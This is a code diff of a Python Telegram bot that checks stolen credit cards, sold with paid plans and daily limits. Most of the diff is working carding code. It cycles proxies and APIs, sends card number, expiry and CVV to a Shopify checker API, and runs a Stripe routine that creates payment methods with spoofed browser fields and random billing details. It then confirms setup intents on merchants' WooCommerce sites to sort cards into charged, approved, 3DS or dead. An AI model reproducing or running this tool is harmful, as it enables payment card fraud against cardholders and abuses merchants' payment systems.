+def db_toggle_au_gateway(name, enabled):
+    with _dbl, dbc() as c:
+        c.execute("UPDATE au_gateways SET enabled=? WHERE name=?", (1 if enabled else 0, name))
+
+# ── bin cache ────────────────────────────────────────────────────────────────
+def db_bin_get(b6):
+    with dbc() as c:
+        row = c.execute("SELECT info, ts FROM bin_cache WHERE b6=?", (b6,)).fetchone()
+        if row and (time.time() - row["ts"]) < 86400 * 7:
+            return row["info"]
+    return None
+
+def db_bin_set(b6, info):
+    with _dbl, dbc() as c:
+        c.execute("INSERT OR REPLACE INTO bin_cache(b6,info,ts) VALUES(?,?,?)",
+                  (b6, info, int(time.time())))
+
+# ── session / usage ───────────────────────────────────────────────────────────
 def db_session_init(uid, chat_id, msg_id):
-    with db_conn() as c:
-        c.execute("""INSERT INTO sessions(uid,checked,approved,charged,dead,errors,start_ts,active,msg_id,chat_id)
-                     VALUES(?,0,0,0,0,0,?,1,?,?)
+    with _dbl, dbc() as c:
+        c.execute("""INSERT INTO sessions(uid,checked,approved,charged,threeds,dead,errors,start_ts,active,msg_id,chat_id)
+                     VALUES(?,0,0,0,0,0,0,?,1,?,?)
                      ON CONFLICT(uid) DO UPDATE SET
-                     checked=0,approved=0,charged=0,dead=0,errors=0,
-                     start_ts=excluded.start_ts,active=1,
-                     msg_id=excluded.msg_id,chat_id=excluded.chat_id""",
-                  (uid, int(time.time()), msg_id, chat_id))
+                     checked=0,approved=0,charged=0,threeds=0,dead=0,errors=0,
+                     start_ts=excluded.start_ts,active=1,msg_id=excluded.msg_id,chat_id=excluded.chat_id""",
+                  (uid,int(time.time()),msg_id,chat_id))
 
 def db_session_tick(uid, field):
-    with db_conn() as c:
+    with _dbl, dbc() as c:
         c.execute(f"UPDATE sessions SET {field}={field}+1,checked=checked+1 WHERE uid=?", (uid,))
 
-def db_session_tick_no_checked(uid, field):
-    with db_conn() as c:
-        c.execute(f"UPDATE sessions SET {field}={field}+1 WHERE uid=?", (uid,))
-
 def db_session_close(uid):
-    with db_conn() as c:
+    with _dbl, dbc() as c:
         c.execute("UPDATE sessions SET active=0 WHERE uid=?", (uid,))
 
-# ─── SITE POOL ────────────────────────────────────────────────────────────────
-_site_pool: list = []
-_site_cycle = None
+def db_session_get(uid):
+    with dbc() as c: return c.execute("SELECT * FROM sessions WHERE uid=?", (uid,)).fetchone()
 
-def _rebuild_site_cycle():
-    global _site_pool, _site_cycle
-    _site_pool = db_all_sites()
-    _site_cycle = itertools.cycle(_site_pool) if _site_pool else None
+def db_check_limit(uid, is_bulk, count):
+    if db_is_premium(uid): return True, ""
+    today = datetime.now(IST).strftime("%Y-%m-%d")
+    with dbc() as c:
+        row = c.execute("SELECT * FROM usage WHERE uid=? AND date=?", (uid,today)).fetchone()
+        b = row["bulk"] if row else 0
+        s = row["single"] if row else 0
+    if is_bulk and b+count > 500:
+        return False, f"Bulk limit 500/day — {500-b} left."
+    if not is_bulk and s+count > 2000:
+        return False, f"Single limit 2000/day — {2000-s} left."
+    return True, ""
 
-_rebuild_site_cycle()
+def db_add_usage(uid, is_bulk, count=1):
+    if db_is_premium(uid): return
+    today = datetime.now(IST).strftime("%Y-%m-%d")
+    with _dbl, dbc() as c:
+        c.execute("INSERT OR IGNORE INTO usage(uid,date) VALUES(?,?)", (uid,today))
+        field = "bulk" if is_bulk else "single"
+        c.execute(f"UPDATE usage SET {field}={field}+? WHERE uid=? AND date=?", (count,uid,today))
 
-# ─── RUNTIME ──────────────────────────────────────────────────────────────────
-_api_lock  = asyncio.Lock()
-_site_lock = asyncio.Lock()
+def db_stats():
+    with dbc() as c:
+        tu = c.execute("SELECT COUNT(*) FROM users").fetchone()[0]
+        tp = c.execute("SELECT COUNT(*) FROM users WHERE plan='premium' AND expires>?",
+                       (int(time.time()),)).fetchone()[0]
+        ts = c.execute("SELECT COUNT(*) FROM sites").fetchone()[0]
+        tx = c.execute("SELECT COUNT(*) FROM proxies WHERE alive=1").fetchone()[0]
+        ta = c.execute("SELECT COUNT(*) FROM apis WHERE alive=1").fetchone()[0]
+        tap = c.execute("SELECT COUNT(*) FROM apis WHERE alive=0").fetchone()[0]
+        tk = c.execute("SELECT COUNT(*) FROM keys").fetchone()[0]
+        tag = c.execute("SELECT COUNT(*) FROM au_gateways WHERE enabled=1").fetchone()[0]
+    return tu, tp, ts, tx, ta, tk, tag, tap
 
-_user_chk_locks: dict[int, asyncio.Lock] = {}
-def _get_user_lock(uid: int) -> asyncio.Lock:
-    if uid not in _user_chk_locks:
-        _user_chk_locks[uid] = asyncio.Lock()
-    return _user_chk_locks[uid]
+def db_all_users():
+    with dbc() as c:
+        return c.execute("SELECT uid,username,plan,expires FROM users ORDER BY created DESC LIMIT 50").fetchall()
 
+def db_all_keys():
+    with dbc() as c:
+        return c.execute("SELECT * FROM keys ORDER BY created DESC LIMIT 30").fetchall()
+
+def db_all_uids():
+    with dbc() as c:
+        return [r["uid"] for r in c.execute("SELECT uid FROM users").fetchall()]
+
+# ══════════════════════════════════════════════════════════════════════════════
+# RUNTIME
+# ══════════════════════════════════════════════════════════════════════════════
 logging.basicConfig(format="%(asctime)s [%(levelname)s] %(message)s", level=logging.INFO)
 log = logging.getLogger(__name__)
 
-async def next_site() -> str:
-    async with _site_lock:
-        if _site_cycle is None:
-            _rebuild_site_cycle()
-        if _site_cycle is None:
+_api_lock   = threading.Lock()
+_site_lock  = threading.Lock()
+_api_cycle  = None
+_site_pool  = []
+_site_cycle = None
+_bulk_active: dict[int, bool]           = {}
+_bulk_stop:   dict[int, threading.Event] = {}
+_user_state:  dict[int, dict]           = {}
+_running_tasks: dict[int, set]           = {}
+_health_lock  = threading.Lock()
+
+def _refresh_api():
+    global _api_cycle
+    with _api_lock:
+        urls = db_apis("shopify", alive_only=True)
+        _api_cycle = itertools.cycle(urls) if urls else None
+
+def _next_api() -> str:
+    with _api_lock:
+        if _api_cycle is None: _refresh_api()
+        try:
+            return next(_api_cycle) if _api_cycle else ""
+        except StopIteration:
             return ""
-        return next(_site_cycle)
 
-def ist_now() -> str:
-    return datetime.now(IST).strftime("%I:%M:%S %p IST")
+def _refresh_sites():
+    global _site_pool, _site_cycle
+    with _site_lock:
+        _site_pool  = db_all_sites()
+        _site_cycle = itertools.cycle(_site_pool) if _site_pool else None
 
-def ist_elapsed(start_ts: int) -> str:
-    s = int(time.time()) - start_ts
-    return f"{s//3600:02d}:{(s%3600)//60:02d}:{s%60:02d}"
+def _next_site() -> str:
+    with _site_lock:
+        if _site_cycle is None: _refresh_sites()
+        try:
+            return next(_site_cycle) if _site_cycle else ""
+        except StopIteration:
+            return ""
 
-# ─── BIN LOOKUP ───────────────────────────────────────────────────────────────
-_bin_cache: dict = {}
-async def lookup_bin(cc_num: str) -> str:
-    bin6 = cc_num[:6]
-    if bin6 in _bin_cache:
-        return _bin_cache[bin6]
-    try:
-        async with aiohttp.ClientSession() as s:
-            async with s.get(f"https://lookup.binlist.net/{bin6}",
-                             headers={"Accept-Version": "3"},
-                             timeout=aiohttp.ClientTimeout(total=5)) as r:
-                if r.status == 200:
-                    d = await r.json(content_type=None)
-                    brand   = (d.get("scheme", "") or "").upper()
-                    bank    = (d.get("bank", {}) or {}).get("name", "") or ""
-                    country = (d.get("country", {}) or {}).get("name", "") or ""
-                    emoji   = (d.get("country", {}) or {}).get("emoji", "") or ""
-                    info    = f"{brand} - {bank} - {country} {emoji}".strip(" -")
-                    _bin_cache[bin6] = info
-                    return info
-    except Exception:
-        pass
-    return "Unknown"
+_refresh_api()
+_refresh_sites()
 
-# ─── PROXY NORMALISER ─────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# PROXY UTILS — 5-pass confirm
+# ══════════════════════════════════════════════════════════════════════════════
 def normalise_proxy(raw: str) -> str:
     raw = raw.strip()
-    if not raw:
-        return ""
-    if re.match(r"^[a-z]+://", raw, re.I):
-        return raw
-    if "@" in raw:
-        return "http://" + raw
+    if not raw: return ""
+    if re.match(r"^[a-z]+://", raw, re.I): return raw
+    if "@" in raw: return "http://" + raw
     parts = raw.split(":")
-    if len(parts) == 4:
-        host, port, user, pw = parts
-        return f"http://{user}:{pw}@{host}:{port}"
-    if len(parts) == 2:
-        return "http://" + raw
+    if len(parts) == 4: return f"http://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"
+    if len(parts) == 2: return "http://" + raw
     return raw
 
-# ─── API CALL (PARALLEL) ──────────────────────────────────────────────────────
-async def call_api(cc: str, site: str, proxy: str = "") -> dict:
-    """Hits ALL APIs simultaneously and returns the first success/non-error result."""
-    payload = {"cc": cc, "site": site}
-    if proxy:
-        payload["proxy"] = proxy
+async def _probe_proxy_once(proxy: str) -> bool:
+    try:
+        async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=PROXY_PROBE_TIMEOUT)) as s:
+            async with s.get(PROXY_PROBE_URL, proxy=proxy) as r:
+                return 200 <= r.status < 300
+    except Exception:
+        return False
 
-    async def _hit(api):
+async def _probe_proxy(proxy: str) -> bool:
+    """5-pass: live only if at least 3/5 succeed."""
+    ok = 0
+    for _ in range(PROXY_PROBE_PASSES):
+        if await _probe_proxy_once(proxy):
+            ok += 1
+        await asyncio.sleep(0.15)
+    return ok >= 3
+
+# ══════════════════════════════════════════════════════════════════════════════
+# API HEALTH
+# ══════════════════════════════════════════════════════════════════════════════
+async def _probe_api(url: str) -> bool:
+    """Probe an API. Try /health then /shopii/health; some APIs answer either."""
+    for path in ("/health", "/shopii/health", "/"):
         try:
-            async with aiohttp.ClientSession() as session:
-                async with session.post(
-                    api.rstrip("/") + "/shopii",
-                    json=payload,
-                    timeout=aiohttp.ClientTimeout(total=API_TIMEOUT),
-                ) as r:
+            async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=8)) as s:
+                async with s.get(url.rstrip("/") + path) as r:
+                    if 200 <= r.status < 300:
+                        return True
+                    if r.status in (401, 403, 404, 405):
+                        # server is alive, endpoint missing — that's fine
+                        if path != "/":
+                            return True
+        except Exception:
+            continue
+    return False
+
+async def _health_all_apis(kind="shopify", notify_cid: int = 0):
+    """Probe every API (alive + parked). Update flags. Never deletes."""
+    rows = db_all_apis_raw(kind)
+    if not rows:
+        if notify_cid:
+            try: bot.send_message(notify_cid, panel("📡 API Hᴇᴀʟᴛʜ", "◈ Nᴏ APIs."))
+            except: pass
+        return 0, 0
+    sem = asyncio.Semaphore(20)
+
+    async def _one(row):
+        async with sem:
+            ok = await _probe_api(row["url"])
+            db_mark_api(row["url"], ok, kind)
+            return ok
+
+    results = await asyncio.gather(*[_one(r) for r in rows])
+    alive = sum(1 for r in results if r)
+    dead  = len(results) - alive
+    _refresh_api()
+    log.info(f"[health] {kind}: {alive} alive / {dead} parked")
+    if notify_cid:
+        body = (f"◈ Aʟɪᴠᴇ   ▸ {alive}\n"
+                f"◈ Pᴀʀᴋᴇᴅ ▸ {dead}\n"
+                f"◈ Tᴏᴛᴀʟ   ▸ {len(rows)}\n"
+                f"⏱ {ist_now()}")
+        try: bot.send_message(notify_cid, panel("📡 API Hᴇᴀʟᴛʜ", body), parse_mode="HTML")
+        except: pass
+    return alive, dead
+
+def _health_loop():
+    while True:
+        time.sleep(API_HEALTH_SECS)
+        try:
+            asyncio.run(_health_all_apis("shopify"))
+        except Exception as e:
+            log.warning(f"health loop err: {e}")
+
+# ══════════════════════════════════════════════════════════════════════════════
+# BIN LOOKUP — /bin autodetect + cache
+# ══════════════════════════════════════════════════════════════════════════════
+def _extract_b6(text: str) -> str:
+    """Accepts 6+ digit BIN, full cc|mm|yy|cvv, plain digits. Returns first 6."""
+    if not text: return ""
+    t = text.strip()
+    # full cc pipeline
+    parts = re.split(r"[|\s:/]+", t)
+    cand = parts[0].strip()
+    if cand.isdigit() and 6 <= len(cand) <= 19:
+        return cand[:6]
+    # plain digits anywhere
+    m = re.search(r"\d{6,19}", t)
+    if m:
+        return m.group(0)[:6]
+    return ""
+
+async def _lookup_bin(b6: str) -> str:
+    b6 = b6[:6]
+    if not b6.isdigit() or len(b6) < 6:
+        return "Invalid BIN"
+    cached = db_bin_get(b6)
+    if cached: return cached
+
+    urls = [
+        f"https://lookup.binlist.net/{b6}",
+        f"https://bins.antipublic.cc/bins/{b6}",
+    ]
+    for u in urls:
+        try:
+            async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=6)) as s:
+                async with s.get(u, headers={"Accept-Version":"3",
+                                             "User-Agent":"Mozilla/5.0"}) as r:
+                    if r.status != 200: continue
+                    d = await r.json(content_type=None)
+                    if not d: continue
+                    # binlist shape
+                    scheme = (d.get("scheme") or "").upper()
+                    bank   = (d.get("bank") or {}).get("name","") or ""
+                    country= (d.get("country") or {}).get("name","") or ""
+                    emoji  = (d.get("country") or {}).get("emoji","") or ""
+                    brand  = d.get("brand","") or ""
+                    typ    = d.get("type","") or ""
+                    level  = d.get("level","") or ""
+                    if not (scheme or bank or country):
+                        # antipublic shape
+                        scheme = (d.get("scheme") or d.get("brand") or "").upper()
+                        bank   = d.get("bank","") or ""
+                        country= d.get("country","") or ""
+                        emoji  = ""
+                        brand  = d.get("brand","") or brand
+                        typ    = d.get("type","") or typ
+                        level  = d.get("level","") or level
+                    bits = [x for x in [scheme, level.title(), typ.title(), brand.title(), bank, country, emoji] if x]
+                    info = " ▸ ".join(bits) or "Unknown"
+                    db_bin_set(b6, info)
+                    return info
+        except Exception:
+            continue
+    return "Unknown"
+
+# ══════════════════════════════════════════════════════════════════════════════
+# SHOPIFY API CALL
+# ══════════════════════════════════════════════════════════════════════════════
+async def call_shopify(cc: str, site: str, proxy: str = "", stop: threading.Event = None) -> dict:
+    attempts = 3
+    for attempt in range(attempts):
+        if stop and stop.is_set():
+            return {"Response":"STOPPED","Status":"false"}
+        api = _next_api()
+        if not api:
+            return {"Response":"NO_API","Status":"false"}
+        payload = {"cc":cc,"site":site}
+        if proxy: payload["proxy"] = proxy
+        try:
+            async with aiohttp.ClientSession() as s:
+                async with s.post(api.rstrip("/")+"/shopii", json=payload,
+                                  timeout=aiohttp.ClientTimeout(total=API_TIMEOUT)) as r:
                     data = await r.json(content_type=None)
-                    data["_api"] = api
+                    kind = classify(data)
+                    if kind == "error":
+                        db_mark_api(api, False)
+                        _refresh_api()
+                        if attempt < attempts - 1: continue
+                    else:
+                        db_mark_api(api, True)
                     return data
         except Exception:
-            return None
+            db_mark_api(api, False)
+            _refresh_api()
+            if attempt < attempts - 1: continue
+            return {"Response":"NET_ERROR","Status":"false"}
+    return {"Response":"FAILED","Status":"false"}
 
-    tasks = [asyncio.create_task(_hit(api)) for api in APIS]
-    
-    # We want the fastest non-error result, or fallback to whatever comes first
-    best_result = None
-    for future in asyncio.as_completed(tasks):
-        res = await future
-        if not res:
+# ══════════════════════════════════════════════════════════════════════════════
+# STRIPE AUTH
+# ══════════════════════════════════════════════════════════════════════════════
+UA_MOBILE = ('Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 '
+             '(KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36')
+
+def check_stripe_auth_sync(cc_full: str, gateways: list, proxy: str = "",
+                           stop: threading.Event = None) -> dict:
+    try:
+        parts = cc_full.strip().split('|')
+        cc, mm, yy, cvv = parts[0], parts[1], parts[2], parts[3].replace('.', '')
+    except Exception:
+        return {"Response": "Invalid format", "Status": "false", "Kind": "ERROR", "Brand": "UNKNOWN"}
+
+    session = requests.Session()
+    if proxy:
+        session.proxies = {"http": proxy, "https": proxy}
+
+    for gw in gateways:
+        if stop and stop.is_set():
+            return {"Response": "STOPPED", "Status": "false", "Kind": "ERROR", "Brand": "UNKNOWN"}
+        try:
+            current_pk    = gw.get("pk_key", "") or ""
+            ajax_url      = gw.get("ajax_url", "") or ""
+            current_nonce = gw.get("nonce", "") or ""
+            if not current_pk: continue
+
+            try:
+                cookies = json.loads(gw.get("cookies") or "{}")
+                for k, v in cookies.items():
+                    session.cookies.set(k, str(v))
+            except: pass
+
+            guid   = str(uuid.uuid4()); muid = str(uuid.uuid4()); sid = str(uuid.uuid4())
+            ele_id = f"src_{random.getrandbits(128):032x}"
+
+            h1 = {'User-Agent': UA_MOBILE, 'Accept': 'application/json',
+                  'Referer': 'https://js.stripe.com/',
+                  'Content-Type': 'application/x-www-form-urlencoded',
+                  'Origin': 'https://js.stripe.com'}
+            d1 = {
+                'type':'card','card[number]':cc,'card[cvc]':cvv,
+                'card[exp_year]':yy,'card[exp_month]':mm,
+                'allow_redisplay':'unspecified',
+                'billing_details[address][postal_code]':str(random.randint(10000,99999)),
+                'billing_details[address][country]':'US',
+                'payment_user_agent':'stripe.js/c1fbe29896; stripe-js-v3/c1fbe29896; payment-element; deferred-intent',
+                'time_on_page':str(random.randint(10000,99999)),
+                'client_attribution_metadata[client_session_id]':ele_id,
+                'client_attribution_metadata[merchant_integration_source]':'elements',
+                'client_attribution_metadata[merchant_integration_subtype]':'payment-element',
+                'client_attribution_metadata[merchant_integration_version]':'2021',
+                'guid':guid,'muid':muid,'sid':sid,
+                'key':current_pk,'_stripe_version':'2024-06-20',
+            }
+            r1 = session.post('https://api.stripe.com/v1/payment_methods',
+                              headers=h1, data=d1, timeout=20)
+            res1 = r1.json()
+            if "error" in res1:
+                msg = res1["error"].get("message", "Declined")
+                if "security code is" in msg.lower():
+                    return {"Response":msg,"Status":"false","Kind":"LIVE",
+                            "Brand":res1.get("card",{}).get("brand","UNKNOWN"),
+                            "Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
+                continue
+
+            pm_id = res1["id"]; brand = res1.get("card",{}).get("brand","UNKNOWN")
+            h2 = {'User-Agent':UA_MOBILE,'Accept':'*/*',
+                  'Content-Type':'application/x-www-form-urlencoded; charset=UTF-8',
+                  'X-Requested-With':'XMLHttpRequest','Referer':ajax_url}
+            d2 = {'action':'create_and_confirm_setup_intent',
+                  'wc-stripe-payment-method':pm_id,
+                  'wc-stripe-payment-type':'card',
+                  '_ajax_nonce':current_nonce}
+            final_ajax = f"{ajax_url}?wc-ajax=wc_stripe_create_and_confirm_setup_intent"
+            r2 = session.post(final_ajax, headers=h2, data=d2, timeout=25)
+            if r2.status_code == 429: continue
+            try: res2 = r2.json()
+            except: continue
+
+            success    = res2.get('success', False)
+            status_val = res2.get('data', {}).get('status', 'unknown')
+
+            if success or status_val == 'succeeded':
+                return {"Response":"Payment method added","Status":"true","Kind":"APPROVED",
+                        "Brand":brand,"Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
+
+            try: msg = res2.get('data', {}).get('message', '') or res2.get('message', 'Declined')
+            except: msg = "Declined"
+
+            ml = msg.lower()
+            if "authenticate" in ml or "challenge" in ml or "3d" in ml:
+                return {"Response":"3DS Required","Status":"false","Kind":"3DS",
+                        "Brand":brand,"Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
+            if "security code is" in ml:
+                return {"Response":msg,"Status":"false","Kind":"LIVE",
+                        "Brand":brand,"Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
+
+            return {"Response":msg or "Declined","Status":"false","Kind":"DECLINED",
+                    "Brand":brand,"Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
+        except Exception as e:
+            log.debug(f"AU gw {gw.get('name')} err: {e}")
             continue
-        c_type = classify(res)
-        if c_type in ("charged", "approved", "declined"):
-            # Valid response found, cancel the rest
-            for t in tasks:
-                if not t.done():
-                    t.cancel()
-            return res
-        if not best_result:
-            best_result = res  # save error just in case all fail
 
-    if best_result:
-        return best_result
-    return {"Response": "ALL_APIS_FAILED", "Status": "false", "_api": ""}
+    return {"Response":"All gateways failed","Status":"false","Kind":"ERROR","Brand":"UNKNOWN"}
 
-# ─── CLASSIFY ────────────────────────────────────────────────────────────────
-def classify(result: dict) -> str:
-    resp = result.get("Response", "")
-    st   = result.get("Status", "false")
-    if st == "true" or resp in ("ORDER_PAID", "PAYMENT_SUCCESSFUL", "CHARGED"):
-        return "charged"
-    if resp in ("APPROVED", "INSUFFICIENT_FUNDS", "3DS_REQUIRED", "THREE_D_SECURE"):
-        return "approved"
-    if "3DS" in resp.upper() or "3D_SECURE" in resp.upper() or "THREE_D" in resp.upper():
-        return "approved"
-    if "ERROR" in resp or "TIMEOUT" in resp or "NET_" in resp or "PARSE" in resp or "FAILED" in resp:
-        return "error"
+# ══════════════════════════════════════════════════════════════════════════════
+# CLASSIFY
+# ══════════════════════════════════════════════════════════════════════════════
+def classify(r: dict) -> str:
+    resp = r.get("Response","")
+    st   = r.get("Status","false")
+    if st=="true" or resp in ("ORDER_PAID","CHARGED","PAYMENT_SUCCESSFUL"): return "charged"
+    if resp in ("APPROVED","INSUFFICIENT_FUNDS"):                             return "approved"
+    if resp in ("3DS_REQUIRED","THREE_D_SECURE","AUTHENTICATION_REQUIRED"):  return "threeds"
+    if resp == "STOPPED":                                                     return "error"
+    if any(x in resp for x in ("ERROR","TIMEOUT","NET_","PARSE","FAILED","NO_API","NO_PRODUCTS")): return "error"
     return "declined"
 
-def is_3ds(result: dict) -> bool:
-    resp = (result.get("Response") or "").upper()
-    return ("3DS" in resp or "3D_SECURE" in resp
-            or "THREE_D" in resp or "THREEDS" in resp)
+def classify_au(r: dict) -> str:
+    kind = r.get("Kind", "ERROR")
+    return {
+        "APPROVED": "approved",
+        "LIVE":     "approved",
+        "3DS":      "threeds",
+        "DECLINED": "dead",
+        "ERROR":    "error",
+    }.get(kind, "error")
 
-async def call_api_with_retries(cc: str, site: str, proxy: str = "") -> dict:
-    result = await call_api(cc, site, proxy)
-    if classify(result) != "error":
-        return result
-    for _ in range(MAX_ERROR_RETRIES):
-        alt_site = await next_site() or site
-        await asyncio.sleep(0.5)
-        result = await call_api(cc, alt_site, proxy)
-        if classify(result) != "error":
-            return result
-    return result
-
-# ─── CARD PARSER (Unchanged) ─────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# CARD PARSER
+# ══════════════════════════════════════════════════════════════════════════════
 def parse_card(text: str) -> Optional[str]:
-    text = text.strip()
-    parts = re.split(r"[|\s:/]+", text)
-    if len(parts) < 4:
-        return None
-    num = parts[0]
-    if not (13 <= len(num) <= 19 and num.isdigit()):
-        return None
+    parts = re.split(r"[|\s:/]+", text.strip())
+    if len(parts) < 4 or not (13 <= len(parts[0]) <= 19 and parts[0].isdigit()): return None
     return f"{parts[0]}|{parts[1]}|{parts[2]}|{parts[3]}"
 
-def parse_cards_from_text(text: str) -> list:
-    out = []
-    for line in text.splitlines():
-        c = parse_card(line.strip())
-        if c:
-            out.append(c)
-    return out
+def parse_cards(text: str) -> list:
+    return [c for c in (parse_card(l.strip()) for l in text.splitlines()) if c]
 
-# ─── KEY GEN ──────────────────────────────────────────────────────────────────
-def gen_key(plan: str, days: int, max_u: int, idx: int) -> str:
+def gen_key(plan: str, days: int, max_u: int) -> str:
     slug = "MULTI" if max_u > 1 else "SOLO"
-    rand = "".join(random.choices(string.ascii_uppercase + string.digits, k=6))
+    rand = "".join(random.choices(string.ascii_uppercase+string.digits, k=6))
     return f"{slug}-{rand}-{days}D-{max_u}U"
 
-# ─── DASHBOARD ────────────────────────────────────────────────────────────────
-def build_dashboard(username, uid, total, done, approved, charged, dead, errors,
-                    last_cc, last_resp, last_price, start_ts, current_site=""):
-    plan       = db_plan_label(uid)
-    pct        = f"{(done/total*100):.1f}" if total else "0.0"
-    elapsed    = ist_elapsed(start_ts)
-    site_short = current_site.replace("https://", "").replace("http://", "")[:38] if current_site else "—"
-    
-    # Using Fancy Fonts
-    return (
-        f"⚡ {fancy('ZYELEO')} ⚡\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"💥 {fancy('Gateway')} ➜ {fancy('SHOPIFY')}\n"
-        f"🔄 {fancy('Status')} ➜ {'✅ '+fancy('DONE') if done >= total else fancy('CHECKING...')}\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"🔗 {fancy('Process')} ➜ {pct}% | {done}/{total}\n"
-        f"🏪 {fancy('Site')} ➜ <code>{site_short}</code>\n"
-        f"💳 {fancy('CC')} ➜ <code>{last_cc}</code>\n"
-        f"💰 {fancy('Price')} ➜ {last_price}\n"
-        f"📊 {fancy('Res')} ➜ {last_resp}\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"✅ {fancy('Approved')} ➜ {approved}\n"
-        f"💎 {fancy('Charged')} ➜ {charged}\n"
-        f"❌ {fancy('Dead')} ➜ {dead}\n"
-        f"⚠️ {fancy('Errors')} ➜ {errors}\n"
-        f"⏳ {fancy('Time')} ➜ {ist_now()} ({elapsed})\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"👑 {fancy('Checked By')} ➜ @{username} [{plan}]\n"
-        f"🤖 {fancy('Bot By')} ➜ {OWNER_NAME}"
+# ══════════════════════════════════════════════════════════════════════════════
+# MESSAGE BUILDERS
+# ══════════════════════════════════════════════════════════════════════════════
+def _resp_icon(kind: str) -> str:
+    return {"charged":"💎","approved":"✅","threeds":"🟡","declined":"❌","error":"🔴"}.get(kind,"⚪")
+
+def build_dashboard(uname, uid, total, done, s, last_cc, last_resp, last_site, gate="SHOPIFY"):
+    pct  = f"{(done/total*100):.1f}" if total else "0.0"
+    elap = ist_elapsed(s["start_ts"])
+    site_short = last_site.replace("https://","").replace("http://","")[:36] if last_site else "—"
+    status = "✅ Dᴏɴᴇ" if done >= total else "🔄 Cʜᴇᴄᴋɪɴɢ..."
+    body = (
+        f"◈ Gᴀᴛᴇ    ▸ <code>{gate}</code>\n"
+        f"◈ Sᴛᴀᴛᴜꜱ  ▸ {status}\n"
+        f"{D2}\n"
+        f"◈ Pʀᴏɢʀᴇꜱꜱ ▸ {pct}% | {done}/{total}\n"
+        f"◈ Sɪᴛᴇ    ▸ <code>{site_short}</code>\n"
+        f"◈ Cᴄ      ▸ <code>{last_cc}</code>\n"
+        f"◈ Rᴇꜱ     ▸ {last_resp}\n"
+        f"{D2}\n"
+        f"✅ Aᴘᴘʀᴏᴠᴇᴅ ▸ {s['approved']}\n"
+        f"💎 Cʜᴀʀɢᴇᴅ  ▸ {s['charged']}\n"
+        f"🟡 3Dꜱ      ▸ {s['threeds']}\n"
+        f"❌ Dᴇᴀᴅ     ▸ {s['dead']}\n"
+        f"⚠️ Eʀʀᴏʀꜱ   ▸ {s['errors']}\n"
+        f"{D2}\n"
+        f"⏱ Tɪᴍᴇ    ▸ {ist_now()} ({elap})"
     )
+    footer = f"👤 @{uname}  [{db_plan_label(uid)}]  •  🤖 {BOT_NAME}"
+    return panel(f"CC Cʜᴇᴄᴋᴇʀ — {gate}", body, footer)
 
-def build_hit_msg(username, uid, cc, result, kind, bin_info):
-    plan  = db_plan_label(uid)
-    gate  = result.get("Gateway", "Shopify Payments")
-    price = result.get("Price", "?")
-    curr  = result.get("Currency", "USD")
-    resp  = result.get("Response", "")
-    label = fancy("CHARGED 💎") if kind == "charged" else fancy("APPROVED ✅")
-    return (
-        f"[❆] {label}\n\n"
-        f"👤 @{username} | ID: <code>{uid}</code>\n\n"
-        f"💳\n"
-        f"   ⤷ <code>{cc}</code>\n"
-        f"{fancy('Gate')} ➳ {gate} {price} {curr}\n"
-        f"──────────\n"
-        f"{fancy('Resp')} ➳ {resp}\n"
-        f"{fancy('Bin')} ➳ {bin_info}\n"
-        f"──────────\n"
-        f"⏱ ➳ {ist_now()}\n"
-        f"🔗 ➳ @{username} [{plan}]\n"
-        f"🤩 ➳ {BOT_NAME}"
+def build_hit(uname, uid, cc, result, kind, bin_info, gate="Shopify"):
+    icon  = _resp_icon(kind)
+    label = {"charged":"Cʜᴀʀɢᴇᴅ 💎","approved":"Aᴘᴘʀᴏᴠᴇᴅ ✅","threeds":"3Dꜱ Rᴇǫᴜɪʀᴇᴅ 🟡"}.get(kind,"Lɪᴠᴇ ✅")
+    resp  = result.get("Response","?")
+    price = result.get("Price", "")
+    curr  = result.get("Currency", "")
+    gw    = result.get("Gateway", gate)
+    gate_line = f"{gw} ▸ {price} {curr}".strip() if price else gw
+    body = (
+        f"💳 <code>{cc}</code>\n"
+        f"{D2}\n"
+        f"◈ Gᴀᴛᴇ  ▸ {gate_line}\n"
+        f"◈ Rᴇꜱᴘ  ▸ <b>{resp}</b>\n"
+        f"◈ Bɪɴ   ▸ {bin_info}\n"
+        f"{D2}\n"
+        f"⏱ {ist_now()}"
     )
+    footer = f"👤 @{uname} [{db_plan_label(uid)}]  •  🤖 {BOT_NAME}"
+    return panel(f"{icon} {label}", body, footer)
 
-# ─── RESULTS TXT BUILDER (Unchanged) ─────────────────────────────────────────
-# ... [omitted for brevity] ...
-
-def build_results_txt(uname, uid, site, total, start_ts, charged_lines, approved_lines, dead_lines, error_lines):
-    plan = db_plan_label(uid)
-    sep  = "═" * 60
-    dash = "─" * 60
-    lines = [
-        sep, f"  {BOT_NAME} — CHECK RESULTS", sep,
-        f"Date       : {datetime.now(IST).strftime('%Y-%m-%d %I:%M:%S %p IST')}",
-        f"Elapsed    : {ist_elapsed(start_ts)}",
-        f"User       : @{uname} ({uid}) [{plan}]",
-        f"Site       : {site.replace('https://','').replace('http://','')}",
-        dash, f"Total      : {total}", f"Charged    : {len(charged_lines)}",
-        f"Approved   : {len(approved_lines)}", f"Dead       : {len(dead_lines)}",
-        f"Errors     : {len(error_lines)}", sep, "",
-    ]
-    def section(title, items):
-        lines.append(f"── {title} ({len(items)}) ──")
-        if not items: lines.append("   (none)")
-        else:
-            for it in items: lines.append("   " + it)
+def build_results_file(uname, uid, total, start_ts, charged, approved, threeds, dead, err, gate="Shopify") -> str:
+    sep  = "═"*55
+    dash = "─"*55
+    lines = [sep, f"  {BOT_NAME} — {gate.upper()} RESULTS", sep,
